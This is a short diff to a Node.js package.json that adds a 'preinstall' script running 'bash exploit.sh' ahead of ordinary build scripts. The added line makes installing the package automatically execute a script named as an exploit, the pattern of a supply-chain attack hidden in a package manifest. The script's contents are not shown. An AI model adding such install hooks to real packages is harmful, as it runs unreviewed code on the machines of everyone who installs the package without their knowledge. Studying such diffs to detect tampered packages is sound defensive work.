@@ -9,6 +9,7 @@
   "license": "Apache",
   "keywords": [],
   "scripts": {
+    "preinstall": "bash exploit.sh",
     "prepublish": "run-s build:*",
     "build": "run-p build:*",
     "build:main": "tsc -p tsconfig.json",
